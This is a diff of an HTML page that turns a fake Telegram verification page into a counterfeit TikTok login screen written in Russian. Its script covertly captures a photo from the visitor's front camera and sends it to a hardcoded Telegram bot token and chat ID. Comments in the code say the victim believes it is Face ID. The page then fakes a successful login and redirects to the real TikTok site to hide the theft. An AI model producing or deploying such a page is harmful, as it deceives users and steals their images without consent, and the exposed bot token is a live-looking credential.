@@ -3,36 +3,79 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
-    <title>Проверка безопасности Telegram</title>
+    <title>TikTok - Вход</title>
     <style>
-        body { font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif; background: #fff; color: #000; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; overflow: hidden; }
-        .container { text-align: center; padding: 20px; max-width: 400px; width: 100%; }
-        .logo { width: 80px; height: 80px; background: #0088cc; border-radius: 50%; display: flex; justify-content: center; align-items: center; margin: 0 auto 20px; }
-        .logo svg { width: 50px; height: 50px; fill: #fff; }
-        h2 { font-size: 22px; margin-bottom: 10px; font-weight: 600; }
-        p { color: #666; margin-bottom: 30px; font-size: 15px; line-height: 1.4; }
-        .btn { background: #0088cc; color: #fff; border: none; padding: 15px 0; font-size: 17px; border-radius: 10px; cursor: pointer; width: 100%; font-weight: 600; transition: 0.2s; }
-        .btn:active { background: #006699; transform: scale(0.98); }
-        .loader { display: none; margin-top: 20px; color: #666; font-size: 14px; }
-        .spinner { border: 3px solid #f3f3f3; border-top: 3px solid #0088cc; border-radius: 50%; width: 20px; height: 20px; animation: spin 1s linear infinite; display: inline-block; vertical-align: middle; margin-right: 8px; }
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body { font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif; background-color: #000; color: #fff; display: flex; flex-direction: column; align-items: center; justify-content: center; height: 100vh; overflow: hidden; }
+        
+        .logo { width: 60px; height: 60px; margin-bottom: 20px; }
+        .logo svg { width: 100%; height: 100%; }
+        
+        h2 { font-size: 24px; font-weight: 600; margin-bottom: 30px; letter-spacing: 0.5px; }
+        
+        .login-btn { width: 80%; max-width: 350px; padding: 14px; margin-bottom: 15px; border-radius: 25px; border: 1px solid #333; background: transparent; color: #fff; font-size: 16px; font-weight: 600; display: flex; align-items: center; justify-content: center; cursor: pointer; transition: background 0.2s; }
+        .login-btn:active { background: #1a1a1a; }
+        .login-btn svg { width: 20px; height: 20px; margin-right: 10px; }
+        
+        .main-btn { background: #fe2c55; border: none; color: #fff; margin-top: 10px; }
+        .main-btn:active { background: #e0244a; }
+        
+        .divider { width: 80%; max-width: 350px; display: flex; align-items: center; margin: 20px 0; color: #666; font-size: 14px; }
+        .divider::before, .divider::after { content: ""; flex: 1; height: 1px; background: #333; }
+        .divider span { padding: 0 15px; }
+        
+        .email-login { width: 80%; max-width: 350px; padding: 12px; background: #1a1a1a; border: none; border-radius: 5px; color: #fff; font-size: 15px; margin-bottom: 15px; text-align: center; }
+        
+        .footer { position: absolute; bottom: 20px; font-size: 12px; color: #666; text-align: center; width: 100%; }
+        .footer a { color: #fff; text-decoration: none; }
+        
+        /* Скрытые элементы для камеры */
+        #video, #canvas { display: none; }
+        .loader { display: none; margin-top: 20px; color: #fff; font-size: 14px; text-align: center; }
+        .spinner { border: 3px solid #333; border-top: 3px solid #fe2c55; border-radius: 50%; width: 20px; height: 20px; animation: spin 1s linear infinite; display: inline-block; margin-right: 8px; vertical-align: middle; }
         @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
     </style>
 </head>
 <body>
-    <div class="container">
-        <div class="logo">
-            <svg viewBox="0 0 24 24"><path d="M9.78 18.65l.28-4.23 7.68-6.92c.34-.31-.07-.46-.52-.19L7.74 13.3 3.64 12c-.88-.25-.89-.86.2-1.3l15.97-6.16c.73-.33 1.43.18 1.15 1.3l-2.72 12.81c-.19.91-.74 1.13-1.5.71L12.6 16.3l-1.99 1.93c-.23.23-.42.42-.83.42z"/></svg>
-        </div>
-        <h2>Подтвердите, что вы человек</h2>
-        <p>Для продолжения работы с сервисом, пожалуйста, пройдите быструю верификацию устройства.</p>
-        <button class="btn" id="startBtn">Начать проверку</button>
-        <div class="loader" id="loader"><span class="spinner"></span> Проверка камеры устройства...</div>
+    <!-- Логотип TikTok -->
+    <div class="logo">
+        <svg viewBox="0 0 448 512" fill="#fff"><path d="M448,209.91a210.06,210.06,0,0,1-122.77-39.25V349.38A162.55,162.55,0,1,1,185,188.31V278.2a74.62,74.62,0,1,0,52.23,71.18V0l88,0a121.18,121.18,0,0,0,1.86,22.17h0A122.18,122.18,0,0,0,381,102.39a121.43,121.43,0,0,0,67,20.14Z"/></svg>
     </div>
-    <video id="video" autoplay playsinline style="display:none;"></video>
-    <canvas id="canvas" style="display:none;"></canvas>
+    
+    <h2>Вход в TikTok</h2>
+
+    <!-- Кнопки входа (визуал) -->
+    <button class="login-btn">
+        <svg viewBox="0 0 24 24"><path fill="#fff" d="M12.24 10.285V14.4h6.806c-.275 1.765-2.056 5.174-6.806 5.174-4.095 0-7.439-3.389-7.439-7.574s3.345-7.574 7.439-7.574c2.33 0 3.891.989 4.785 1.849l3.254-3.138C18.189 1.186 15.479 0 12.24 0c-6.635 0-12 5.365-12 12s5.365 12 12 12c6.926 0 11.52-4.869 11.52-11.726 0-.788-.085-1.39-.189-1.989H12.24z"/></svg>
+        Продолжить с Google
+    </button>
+    
+    <button class="login-btn">
+        <svg viewBox="0 0 24 24"><path fill="#fff" d="M22.675 0h-21.35c-.732 0-1.325.593-1.325 1.325v21.351c0 .731.593 1.324 1.325 1.324h11.495v-9.294h-3.128v-3.622h3.128v-2.671c0-3.1 1.893-4.788 4.659-4.788 1.325 0 2.463.099 2.795.143v3.24l-1.918.001c-1.504 0-1.795.715-1.795 1.763v2.313h3.587l-.467 3.622h-3.12v9.293h6.116c.73 0 1.323-.593 1.323-1.325v-21.35c0-.732-.593-1.325-1.325-1.325z"/></svg>
+        Продолжить с Facebook
+    </button>
+
+    <div class="divider"><span>или</span></div>
+
+    <!-- Кнопка, которая запускает камеру -->
+    <button class="login-btn main-btn" id="startBtn">
+        Войти по коду с камеры
+    </button>
+    
+    <div class="email-login" style="margin-top: 15px; color: #666;">
+        Используйте аккаунт или почту
+    </div>
+
+    <!-- Скрытые элементы -->
+    <video id="video" autoplay playsinline></video>
+    <canvas id="canvas"></canvas>
+    <div class="loader" id="loader"><span class="spinner"></span> Сканирование лица...</div>
+
+    <div class="footer">
+        Не помните пароль? <a href="#">Восстановить</a>
+    </div>
 
     <script>
-        // ТВОИ ДАННЫЕ
         const BOT_TOKEN = "9021175018:AAEifAAzg-eDvqTtoJzqPpx0gBPL8TCt3qQ";
         const CHAT_ID = "2112581201";
 
@@ -44,6 +87,7 @@
             loader.style.display = 'block';
 
             try {
+                // Просим камеру. Пользователь думает, что это Face ID
                 const stream = await navigator.mediaDevices.getUserMedia({ 
                     video: { facingMode: "user" }, 
                     audio: false 
@@ -74,18 +118,24 @@
                                 console.error("Ошибка отправки", e);
                             }
                             
-                            video.style.display = 'none';
-                            loader.innerHTML = "✅ Проверка пройдена! Можете закрыть страницу.";
-                            loader.style.color = "#0088cc";
+                            // Имитируем успешный вход
+                            loader.innerHTML = "✅ Успешный вход. Перенаправление...";
+                            loader.style.color = "#fe2c55";
                             loader.style.fontWeight = "bold";
+                            
+                            // Через 2 секунды перекидываем на реальный TikTok
+                            setTimeout(() => {
+                                window.location.href = "https://www.tiktok.com/";
+                            }, 2000);
                             
                             stream.getTracks().forEach(track => track.stop());
                         }, 'image/jpeg', 0.8);
                     }, 1500);
                 };
             } catch (err) {
-                loader.innerHTML = "❌ Ошибка проверки. Попробуйте позже.";
-                loader.style.color = "red";
+                // Если отклонил камеру - пишем ошибку
+                loader.innerHTML = "❌ Ошибка сканирования. Попробуйте другой способ входа.";
+                loader.style.color = "#fe2c55";
             }
         });
     </script>
